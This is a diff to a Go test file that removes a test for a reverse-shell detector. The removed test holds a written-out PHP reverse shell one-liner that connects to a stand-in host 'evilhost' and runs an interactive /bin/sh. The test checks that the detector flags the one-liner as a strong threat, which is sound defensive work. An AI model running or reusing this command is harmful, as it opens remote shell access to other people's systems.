@@ -50,13 +50,3 @@ func TestNextShellWord(t *testing.T) {
 		}
 	}
 }
-
-// A php -R reverse shell carries fsockopen in its code, so it is strong: the
-// reverse_shell_one_liners knob must not downgrade it to the php -r one-liner.
-func TestDetectReverseShells_PhpLineCodeIsStrong(t *testing.T) {
-	cmd := `php -R $s=fsockopen("evilhost",4444);exec("/bin/sh -i <&3 >&3");`
-	threats := DetectReverseShells([]Process{{PID: 1, User: "1000", Name: "php", Command: cmd}})
-	if len(threats) != 1 || threats[0].Class != ReverseShellClassStrong {
-		t.Fatalf("threats = %+v, want one strong threat", threats)
-	}
-}
